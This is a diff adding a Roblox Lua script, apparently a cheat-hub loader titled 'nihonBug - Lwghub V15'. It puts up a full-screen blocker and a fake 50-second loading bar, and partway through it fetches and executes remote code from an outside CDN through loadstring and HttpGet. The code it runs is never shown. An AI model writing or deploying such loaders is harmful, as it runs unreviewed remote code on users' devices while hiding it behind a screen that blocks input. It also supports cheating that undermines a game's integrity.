@@ -1,0 +1,91 @@
+-- Player reference
+local Players = game:GetService("Players")
+local lp = Players.LocalPlayer
+
+-- GUI
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.IgnoreGuiInset = true
+ScreenGui.ResetOnSpawn = false
+ScreenGui.Parent = lp:WaitForChild("PlayerGui")
+
+-- Fullscreen blocker (blocks all touches)
+local blocker = Instance.new("TextButton")
+blocker.Size = UDim2.new(1,0,1,0)
+blocker.Position = UDim2.new(0,0,0,0)
+blocker.BackgroundTransparency = 1
+blocker.Text = ""
+blocker.Modal = true
+blocker.ZIndex = 9999
+blocker.Parent = ScreenGui
+
+-- Background
+local bg = Instance.new("Frame", ScreenGui)
+bg.Size = UDim2.new(1,0,1,0)
+bg.BackgroundColor3 = Color3.fromRGB(0,0,0)
+bg.BackgroundTransparency = 0.2
+bg.BorderSizePixel = 0
+
+-- Blur effect
+local blur = Instance.new("BlurEffect", game.Lighting)
+blur.Size = 15
+
+-- Title
+local title = Instance.new("TextLabel", bg)
+title.Size = UDim2.new(1,0,0,30)
+title.Position = UDim2.new(0,0,0.45,0)
+title.Text = "nihonBug - Lwghub V15"
+title.TextSize = 18
+title.Font = Enum.Font.Gotham
+title.TextColor3 = Color3.fromRGB(255,255,255)
+title.BackgroundTransparency = 1
+title.TextXAlignment = Enum.TextXAlignment.Center
+title.TextYAlignment = Enum.TextYAlignment.Center
+
+-- Loading bar
+local barBg = Instance.new("Frame", bg)
+barBg.Size = UDim2.new(0.6,0,0.03,0)
+barBg.Position = UDim2.new(0.2,0,0.55,0)
+barBg.BackgroundColor3 = Color3.fromRGB(50,50,50)
+barBg.BackgroundTransparency = 0.3
+barBg.BorderSizePixel = 0
+Instance.new("UICorner", barBg).CornerRadius = UDim.new(0,15)
+
+local bar = Instance.new("Frame", barBg)
+bar.Size = UDim2.new(0,0,1,0)
+bar.BackgroundColor3 = Color3.fromRGB(0,255,0)
+bar.BorderSizePixel = 0
+Instance.new("UICorner", bar).CornerRadius = UDim.new(0,15)
+
+-- Function to run your script safely
+local function runScript()
+    if lp and lp.Character then
+        pcall(function()
+            -- 🔥 Your new script
+            ID="dfc303eb-0aef-4b28-ab74-18cdf5f2dfd3";
+            loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()
+        end)
+    else
+        lp.CharacterAdded:Wait()
+        runScript()
+    end
+end
+
+-- Loading animation (50 seconds total)
+local totalTime = 50
+spawn(function()
+    for i = 1,100 do
+        bar.Size = UDim2.new(i/100,0,1,0)
+        title.Text = "nihonBug - Lwghub V15 "..i.."%"
+
+        if i == 20 then
+            spawn(runScript) -- run your script at 20%
+        end
+
+        wait(totalTime/100) -- increment progress
+    end
+
+    title.Text = "Loaded!"
+    wait(1)
+    ScreenGui:Destroy()
+    blur:Destroy()
+end)
